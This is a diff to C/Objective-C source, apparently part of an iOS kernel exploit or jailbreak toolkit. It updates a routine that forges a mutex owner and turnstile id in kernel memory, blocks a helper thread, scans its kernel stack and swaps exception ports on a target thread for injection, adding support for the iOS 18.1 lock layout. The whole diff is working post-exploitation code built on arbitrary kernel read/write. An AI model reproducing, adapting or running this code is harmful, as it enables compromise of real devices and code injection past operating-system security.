@@ -233,15 +233,29 @@ static uint64_t pump_caller_fast(void *ctx, uint64_t fn, const uint64_t a[8], in
 
 // ---------------- exception-port swap ----------------
 static uint64_t g_O, g_D; static uint32_t g_Octid; static mach_port_t g_dport;
-typedef struct { uint32_t flags, ast, L0, tsid, lo, hi; } dmutex;
+typedef struct { uint32_t flags, ast, L0, context, lo, hi; } dmutex;
 static int dm_read(dmutex *m) { uint8_t b[0x18]; if (kr(g_D + O->i_th_mutex - 8, b, 0x18)) return -1; memcpy(m, b, 0x18); return 0; }
-// dummy mutex state.lo := v (owner ctid | flags), turnstile id := tsid. The mutex is two qwords: {group, tsid} and {state, 0}.
+// iOS 18.1 stores {turnstile id, type} in L0 and the group/context at +4; iOS 27 stores the turnstile id at +4.
+// The fake owner lives in the state word at +8.
+static uint32_t dm_tsid(const dmutex *m) { return g_lara_ios18_1 ? (m->L0 & 0x00ffffffu) : m->context; }
 static int dm_set(uint32_t v, uint32_t tsid) {
     dmutex m; uint64_t M = g_D + O->i_th_mutex; if (dm_read(&m)) return -1;
-    if (m.ast || m.hi || (m.L0 >> 24) != 0x22) { L(@"[INJ] dummy mutex not as expected (ast %x L0 %x hi %x)", m.ast, m.L0, m.hi); return -1; }
+    if (m.ast || m.hi || (m.L0 >> 24) != 0x22 ||
+        (g_lara_ios18_1 && (m.context != 0x20 || (tsid & 0xff000000u)))) {
+        L(@"[INJ] dummy mutex not as expected (ast %x L0 %x context %x hi %x tsid %x)", m.ast, m.L0, m.context, m.hi, tsid);
+        return -1;
+    }
     if (kw("mutex state", M + 8, v)) return -1;
-    if (m.tsid != tsid && kw("mutex tsid", M, ((uint64_t)tsid << 32) | m.L0)) return -1;
-    if (dm_read(&m) || m.lo != v || m.tsid != tsid || (m.L0 >> 24) != 0x22 || m.ast || m.hi) { L(@"[INJ] dummy mutex readback wrong"); return -1; }
+    if (g_lara_ios18_1) {
+        uint32_t newL0 = (m.L0 & 0xff000000u) | tsid;
+        if ((m.L0 & 0x00ffffffu) != tsid &&
+            kw("mutex turnstile id", M, ((uint64_t)m.context << 32) | newL0)) return -1;
+    } else if (m.context != tsid && kw("mutex tsid", M, ((uint64_t)tsid << 32) | m.L0)) return -1;
+    if (dm_read(&m) || m.lo != v || dm_tsid(&m) != tsid ||
+        (g_lara_ios18_1 && m.context != 0x20) || (m.L0 >> 24) != 0x22 || m.ast || m.hi) {
+        L(@"[INJ] dummy mutex readback wrong");
+        return -1;
+    }
     return 0;
 }
 typedef struct { mach_port_t port; uint32_t mask, behavior; kern_return_t kr; volatile int done;  volatile int go; } swap_arg;
@@ -251,7 +265,8 @@ static void *swap_helper(void *p) { swap_arg *a = p; while (!a->go) usleep(1000)
 // installs (port, behavior) for the exceptions in `mask` on the kernel thread whose thread_ro is tro
 static int swap_ports(uint64_t tro, uint32_t mask, mach_port_t port, uint32_t behavior) {
     dmutex m; uint64_t D_tro = k64(g_D + O->i_th_tro); if (dm_read(&m)) return -1;
-    CHECK(m.lo == 0 && m.tsid == 0, "dummy mutex busy (%x %x)", m.lo, m.tsid);
+    CHECK(m.lo == 0 && dm_tsid(&m) == 0 && (!g_lara_ios18_1 || m.context == 0x20),
+          "dummy mutex busy (state %x turnstile %x context %x)", m.lo, dm_tsid(&m), m.context);
     // While the dummy's mutex is held by the fake owner, anything that takes this task's lock and then a thread's
     // mutex (proc_pid_rusage from a system daemon: task_update_cpu_time_qos_stats) sleeps on it with the task lock
     // held. Nothing in here may need the task lock during that time - so the helper thread is created and looked up
@@ -261,11 +276,11 @@ static int swap_ports(uint64_t tro, uint32_t mask, mach_port_t port, uint32_t be
     if (!H) { a.go = -1; L(@"[INJ] helper kernel thread not found"); return -1; }
     if (dm_set(g_Octid, 0)) { a.go = -1; return -1; }
     a.go = 1; double t0 = CFAbsoluteTimeGetCurrent(); int blocked = 0;
-    while (CFAbsoluteTimeGetCurrent() - t0 < 8 && !a.done) { if (dm_read(&m)) break; if (m.lo == (g_Octid | 0x40000000u) && m.tsid) { blocked = 1; break; } usleep(50000); }
+    while (CFAbsoluteTimeGetCurrent() - t0 < 8 && !a.done) { if (dm_read(&m)) break; if (m.lo == (g_Octid | 0x40000000u) && dm_tsid(&m)) { blocked = 1; break; } usleep(50000); }
     if (!blocked) {     // undo the fake lock if the helper is not waiting on it
         L(@"[INJ] helper did not block (done %d kr 0x%x state %x)", a.done, a.kr, m.lo); if (a.done && m.lo == g_Octid) dm_set(0, 0); return -1; }
     // from here on the helper sleeps on the fake lock: whatever happens, the release below must run
-    uint32_t tsid = m.tsid; uint64_t ks = k64(H + O->i_th_kstack), slot = 0; static uint8_t pg[0x4000]; int e = 0;
+    uint32_t tsid = dm_tsid(&m); uint64_t ks = k64(H + O->i_th_kstack), slot = 0; static uint8_t pg[0x4000]; int e = 0;
     if (!kp_ok(ks)) { L(@"[INJ] helper kernel stack not found (0x%llx 0x%llx)", H, ks); e = -1; }
     // The frame of the sleeping call lies near the top of the 16 KB stack: read downwards from there, 0x200 bytes at a
     // time, and look after every step (the fake lock is held meanwhile - every read saved shortens that).
@@ -291,7 +306,8 @@ static int swap_ports(uint64_t tro, uint32_t mask, mach_port_t port, uint32_t be
     kern_return_t k = thread_set_exception_ports(g_dport, 0, port, behavior, ARM_THREAD_STATE64);
     for (int i = 0; i < 100 && !a.done; i++) usleep(50000);
     CHECK(k == KERN_SUCCESS && a.done && a.kr == KERN_SUCCESS, "swap call results %d / done %d kr 0x%x", k, a.done, a.kr);
-    if (dm_read(&m) || m.lo || m.tsid) L(@"[INJ] warning: dummy mutex left as %x / %x", m.lo, m.tsid);
+    if (dm_read(&m) || m.lo || dm_tsid(&m) || (g_lara_ios18_1 && m.context != 0x20))
+        L(@"[INJ] warning: dummy mutex left as state %x turnstile %x context %x", m.lo, dm_tsid(&m), m.context);
     if (e) return -1;
     uint64_t act = k64(tro + O->i_tro_actions); CHECK(kp_ok(act), "no exception actions on the target (0x%llx)", act);
     for (int i = 1; i < 14; i++) if (mask & (1u << i)) { uint8_t ent[0x18]; if (kr(act + 32ull * i, ent, 0x18)) return -1;
